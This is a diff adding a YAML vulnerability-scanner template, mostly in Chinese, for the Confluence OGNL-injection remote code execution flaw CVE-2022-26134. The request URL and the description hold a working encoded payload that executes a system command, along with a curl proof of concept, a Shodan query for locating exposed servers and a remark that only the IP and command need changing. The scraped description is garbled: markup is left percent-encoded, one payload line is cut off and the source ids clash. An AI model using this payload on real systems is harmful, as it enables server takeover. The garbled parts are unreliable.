@@ -1,0 +1,109 @@
+Id:
+VulnIde: 'vuln-Tss-5434'
+Name: 'Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）'
+CVEId: 'CVE-2022-26134'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/%24%7BClass.forName%28%22com.opensymphony.webwork.ServletActionContext%22%29.getMethod%28%22getResponse%22%2Cnull%29.invoke%28null%2Cnull%29.setHeader%28%22X-Cmd-Response%22%2CClass.forName%28%22javax.script.ScriptEngineManager%22%29.newInstance%28%29.getEngineByName%28%22nashorn%22%29.eval%28%22var%20d%3D%27%27%3Bvar%20i%20%3D%20java.lang.Runtime.getRuntime%28%29.exec%28%27whoami%27%29.getInputStream%28%29%3B%20while%28i.available%28%29%29d%2B%3DString.fromCharCode%28i.read%28%29%29%3Bd%22%29%29%7D/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#Confluence-CVE-2022 - 26134%3C/p%3E
+  %3Ch1%3E# 傻瓜在 Shodan%3C/h1%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://www.shodan.io/search?query=http.favicon.hash%3A-305179312&page=2
+  %3C/pre%3E
+  %3Cp%3E##卷曲的poc%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ecurl -v http://10.0.0.247:8090/%24%7BClass.forName%28%22com.opensymphony.webwork.ServletActionContext%22%29.getMethod%28%22getResponse%22%2Cnull%29.invoke%28null%2Cnull%29.setHeader%28%22X-Cmd-Response%22%2CClass.forName%28%22javax.script.ScriptEngineManager%22%29.newInstance%28%29.getEngineByName%28%22nashorn%22%29.eval%28%22var%20d%3D%27%27%3Bvar%20i%20%3D%20java.lang.Runtime.getRuntime%28%29.exec%28%27whoami%27%29.getInputStream%28%29%3B%20while%28i.available%28%29%29d%2B%3DString.fromCharCode%28i.read%28%29%29%3Bd%22%29%29%7D/
+  %3C/pre%3E
+  %3Ch1%3E# 只需修改 IP 和命令即可%3C/h1%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # Confluence-CVE-2022-26134
+  ## dork en shodan
+  ```
+  https://www.shodan.io/search?query=http.favicon.hash%3A-305179312&page=2
+  ```
+  ## Curl poc
+  ```
+  curl -v http://10.0.0.247:8090/%24%7BClass.forName%28%22com.opensymphony.webwork.ServletActionContext%22%29.getMethod%28%22getResponse%22%2Cnull%29.invoke%28null%2Cnull%29.setHeader%2
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9235）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109235
+  https://github.com/Y000o/Confluence-CVE-2022-26134
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+    Description: |
+      【语料描述】Atlassian Confluence 远程代码执行漏洞（CVE-2022-26134）
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#Confluence-CVE-2022 - 26134%3C/p%3E
+      %3Ch1%3E# 傻瓜在 Shodan%3C/h1%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://www.shodan.io/search?query=http.favicon.hash%3A-305179312&page=2
+      %3C/pre%3E
+      %3Cp%3E##卷曲的poc%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ecurl -v http://10.0.0.247:8090/%24%7BClass.forName%28%22com.opensymphony.webwork.ServletActionContext%22%29.getMethod%28%22getResponse%22%2Cnull%29.invoke%28null%2Cnull%29.setHeader%28%22X-Cmd-Response%22%2CClass.forName%28%22javax.script.ScriptEngineManager%22%29.newInstance%28%29.getEngineByName%28%22nashorn%22%29.eval%28%22var%20d%3D%27%27%3Bvar%20i%20%3D%20java.lang.Runtime.getRuntime%28%29.exec%28%27whoami%27%29.getInputStream%28%29%3B%20while%28i.available%28%29%29d%2B%3DString.fromCharCode%28i.read%28%29%29%3Bd%22%29%29%7D/
+      %3C/pre%3E
+      %3Ch1%3E# 只需修改 IP 和命令即可%3C/h1%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # Confluence-CVE-2022-26134
+      ## dork en shodan
+      ```
+      https://www.shodan.io/search?query=http.favicon.hash%3A-305179312&page=2
+      ```
+      ## Curl poc
+      ```
+      curl -v http://10.0.0.247:8090/%24%7BClass.forName%28%22com.opensymphony.webwork.ServletActionContext%22%29.getMethod%28%22getResponse%22%2Cnull%29.invoke%28null%2Cnull%29.setHeader%2
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9235）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9235)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9235). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
